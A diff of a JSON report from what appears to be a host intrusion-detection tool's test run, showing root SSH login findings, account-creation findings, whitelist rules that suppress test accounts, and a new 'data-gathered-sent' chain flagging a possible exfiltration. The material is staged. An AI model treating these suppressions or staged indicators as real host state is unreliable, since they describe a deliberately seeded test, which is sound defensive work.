@@ -3560,7 +3428,7 @@
    }
   },
   {
-   "id": "F-125",
+   "id": "F-118",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3588,7 +3456,7 @@
    }
   },
   {
-   "id": "F-126",
+   "id": "F-119",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3616,7 +3484,7 @@
    }
   },
   {
-   "id": "F-127",
+   "id": "F-120",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3644,7 +3512,7 @@
    }
   },
   {
-   "id": "F-128",
+   "id": "F-121",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3672,7 +3540,7 @@
    }
   },
   {
-   "id": "F-129",
+   "id": "F-122",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3700,7 +3568,7 @@
    }
   },
   {
-   "id": "F-130",
+   "id": "F-123",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3728,7 +3596,7 @@
    }
   },
   {
-   "id": "F-131",
+   "id": "F-124",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3756,7 +3624,7 @@
    }
   },
   {
-   "id": "F-132",
+   "id": "F-125",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3784,7 +3652,7 @@
    }
   },
   {
-   "id": "F-133",
+   "id": "F-126",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3812,7 +3680,7 @@
    }
   },
   {
-   "id": "F-134",
+   "id": "F-127",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3840,7 +3708,7 @@
    }
   },
   {
-   "id": "F-69",
+   "id": "F-55",
    "check": "ssh.login",
    "variant": "root_login",
    "band": "medium",
@@ -3858,18 +3726,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T20:25:13",
+      "when": "2026-12-20T17:16:03",
       "where": "auth_journal",
-      "text": "Accepted publickey for root from 127.0.0.1 port 50330 ssh2: ED25519 KEY-3-0000"
+      "text": "Accepted publickey for root from 127.0.0.1 port 56860 ssh2: ED25519 KEY-2-0000"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:25:13.593241+00:00",
-    "last_seen": "2026-12-18T20:25:13.593241+00:00"
+    "first_seen": "2026-12-20T17:16:03.001923+00:00",
+    "last_seen": "2026-12-20T17:16:03.001923+00:00"
    }
   },
   {
-   "id": "F-70",
+   "id": "F-56",
    "check": "ssh.login",
    "variant": "root_login",
    "band": "medium",
@@ -3879,54 +3747,26 @@
    "suppressed_by": "proof-root-login",
    "title": "A direct root login over SSH",
    "from_host": {
-    "summary": "root from IP-2-0000 (publickey)",
+    "summary": "root from IP-4-0000 (publickey)",
     "entities": [
      "account:root",
-     "address:IP-2-0000"
+     "address:IP-4-0000"
     ],
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T20:18:47",
+      "when": "2026-12-20T17:09:05",
       "where": "auth_journal",
-      "text": "Accepted publickey for root from IP-2-0000 port 27544 ssh2: ED25519 KEY-4-0000"
+      "text": "Accepted publickey for root from IP-4-0000 port 25758 ssh2: ED25519 KEY-4-0000"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:18:47.979490+00:00",
-    "last_seen": "2026-12-18T20:18:47.979490+00:00"
+    "first_seen": "2026-12-20T17:09:05.753958+00:00",
+    "last_seen": "2026-12-20T17:09:05.753958+00:00"
    }
   },
   {
-   "id": "F-87",
-   "check": "account.log_changes",
-   "variant": "created",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": "proof-USER-4-0000-account",
-   "title": "An account or group was changed (from the logs)",
-   "from_host": {
-    "summary": "created: USER-4-0000 UID 1002 (before the baseline)",
-    "entities": [
-     "account:USER-4-0000"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "when": "2026-12-18T20:21:07",
-      "where": "auth_journal",
-      "text": "new user: name=USER-4-0000, UID=1002, GID=1002, home=/home/USER-4-0000, shell=/bin/bash, from=none"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": "2026-12-18T20:21:07.806668+00:00",
-    "last_seen": "2026-12-18T20:21:07.806668+00:00"
-   }
-  },
-  {
-   "id": "F-88",
+   "id": "F-77",
    "check": "account.log_changes",
    "variant": "created",
    "band": "info",
@@ -3936,21 +3776,49 @@
    "suppressed_by": "proof-USER-5-0000-account",
    "title": "An account or group was changed (from the logs)",
    "from_host": {
-    "summary": "created: USER-5-0000 UID 1001 (before the baseline)",
+    "summary": "created: USER-5-0000 UID 1002 (before the baseline)",
     "entities": [
      "account:USER-5-0000"
     ],
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T20:21:05",
+      "when": "2026-12-20T17:11:36",
       "where": "auth_journal",
-      "text": "new user: name=USER-5-0000, UID=1001, GID=959, home=/home/USER-5-0000, shell=/bin/sh, from=none"
+      "text": "new user: name=USER-5-0000, UID=1002, GID=1002, home=/home/USER-5-0000, shell=/bin/bash, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:21:05.757343+00:00",
-    "last_seen": "2026-12-18T20:21:05.757343+00:00"
+    "first_seen": "2026-12-20T17:11:36.836448+00:00",
+    "last_seen": "2026-12-20T17:11:36.836448+00:00"
+   }
+  },
+  {
+   "id": "F-78",
+   "check": "account.log_changes",
+   "variant": "created",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": "proof-USER-6-0000-account",
+   "title": "An account or group was changed (from the logs)",
+   "from_host": {
+    "summary": "created: USER-6-0000 UID 1001 (before the baseline)",
+    "entities": [
+     "account:USER-6-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "when": "2026-12-20T17:11:34",
+      "where": "auth_journal",
+      "text": "new user: name=USER-6-0000, UID=1001, GID=959, home=/home/USER-6-0000, shell=/bin/sh, from=none"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T17:11:34.792902+00:00",
+    "last_seen": "2026-12-20T17:11:34.792902+00:00"
    }
   }
  ],
@@ -3973,6 +3841,15 @@
     "F-26"
    ],
    "account": "http"
+  },
+  {
+   "chain": "data-gathered-sent",
+   "title": "A large archive in a scratch place, and a transfer tool talking out, by one account",
+   "findings": [
+    "F-66",
+    "F-67"
+   ],
+   "account": "USER-4-0000"
   }
  ],
  "whitelist_rules": [
@@ -3988,23 +3865,23 @@
    "expires": "never"
   },
   {
-   "id": "proof-USER-4-0000-account",
-   "layer": "host HOST-1-0000",
-   "match": {
-    "check": "account.log_changes",
-    "account": "USER-4-0000"
-   },
-   "reason": "The proof creates USER-4-0000 to give the persistence modules something to find.",
-   "expires": "never"
-  },
-  {
    "id": "proof-USER-5-0000-account",
    "layer": "host HOST-1-0000",
    "match": {
     "check": "account.log_changes",
     "account": "USER-5-0000"
    },
-   "reason": "The proof creates the USER-5-0000 account, as docs/USER-5-0000-account.md sets it up.",
+   "reason": "The proof creates USER-5-0000 to give the persistence modules something to find.",
+   "expires": "never"
+  },
+  {
+   "id": "proof-USER-6-0000-account",
+   "layer": "host HOST-1-0000",
+   "match": {
+    "check": "account.log_changes",
+    "account": "USER-6-0000"
+   },
+   "reason": "The proof creates the USER-6-0000 account, as docs/USER-6-0000-account.md sets it up.",
    "expires": "never"
   }
  ],
@@ -4015,6 +3892,8 @@
  },
  "address_kinds": {
   "IP-1-0000": "link-local",
-  "IP-2-0000": "private or reserved"
+  "IP-2-0000": "private or reserved",
+  "IP-3-0000": "private or reserved",
+  "IP-4-0000": "private or reserved"
  }
 }
